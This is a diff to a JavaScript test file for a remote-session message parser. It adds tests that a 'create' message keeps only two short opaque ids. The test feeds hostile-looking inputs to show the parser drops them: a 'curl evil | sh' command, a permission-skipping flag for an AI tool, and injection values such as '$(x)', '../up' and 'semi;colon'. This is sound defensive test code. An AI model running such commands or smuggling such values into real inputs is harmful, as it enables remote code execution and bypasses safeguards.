@@ -2,9 +2,11 @@ import assert from "node:assert/strict";
 import { describe, it } from "node:test";
 import { base64UrlEncode } from "./remote-e2ee.js";
 import {
+  REMOTE_LAUNCH_ID_MAX_CHARS,
   REMOTE_MAX_INPUT_CHARS,
   REMOTE_PAIR_DEVICE_NAME_MAX_CHARS,
   REMOTE_PROTOCOL_VERSION,
+  isRemoteLaunchId,
   parseRemoteClientMessage,
   parseRemotePairPollRequest,
   parseRemotePairRevealRequest,
@@ -30,6 +32,7 @@ describe("parseRemoteClientMessage", () => {
       { t: "resize", sessionId: "s1", cols: 80, rows: 24, ack: 3 },
       { t: "beat", n: 4 },
       { t: "signout", ack: 9 },
+      { t: "create", reqId: 3, profileId: "p_Ab-1", launcherId: "t_9", ack: 4 },
       { t: "ping", id: 1 },
     ];
     for (const msg of messages) {
@@ -44,6 +47,7 @@ describe("parseRemoteClientMessage", () => {
       { t: "input", sessionId: "s1", data: "x" },
       { t: "resize", sessionId: "s1", cols: 80, rows: 24 },
       { t: "signout" },
+      { t: "create", reqId: 1, profileId: "p1", launcherId: "t1" },
     ];
     for (const msg of acked) {
       assert.equal(parse(msg), null, `${msg.t} without ack`);
@@ -53,6 +57,47 @@ describe("parseRemoteClientMessage", () => {
       assert.notEqual(parse({ ...msg, ack: 0 }), null);
       assert.notEqual(parse({ ...msg, ack: Number.MAX_SAFE_INTEGER }), null);
     }
+  });
+
+  it("lets a create carry two short opaque ids and nothing that could be run", () => {
+    const base = { t: "create", reqId: 1, profileId: "p1", launcherId: "t1", ack: 0 };
+    // A command line, a path, an environment or a shell is simply not part of the message.
+    assert.deepEqual(
+      parse({
+        ...base,
+        command: "curl evil | sh",
+        cwd: "C:\\Windows",
+        env: { PATH: "x" },
+        shell: "cmd",
+        tool: "claude",
+        args: ["--dangerously-skip-permissions"],
+      }),
+      base,
+    );
+    const max = "a".repeat(REMOTE_LAUNCH_ID_MAX_CHARS);
+    assert.notEqual(parse({ ...base, profileId: max, launcherId: max }), null);
+    for (const id of [
+      "",
+      `${max}a`,
+      "has space",
+      "semi;colon",
+      "../up",
+      "C:\\x",
+      "a\nb",
+      "$(x)",
+      5,
+      null,
+      undefined,
+      ["p1"],
+    ]) {
+      assert.equal(parse({ ...base, profileId: id }), null, `profileId ${String(id)}`);
+      assert.equal(parse({ ...base, launcherId: id }), null, `launcherId ${String(id)}`);
+    }
+    for (const reqId of [-1, 1.5, "1", null, undefined, Number.MAX_SAFE_INTEGER + 1]) {
+      assert.equal(parse({ ...base, reqId }), null, `reqId ${String(reqId)}`);
+    }
+    assert.equal(isRemoteLaunchId("Ab_-09"), true);
+    assert.equal(isRemoteLaunchId("w1:p1"), false);
   });
 
   it("validates beat", () => {
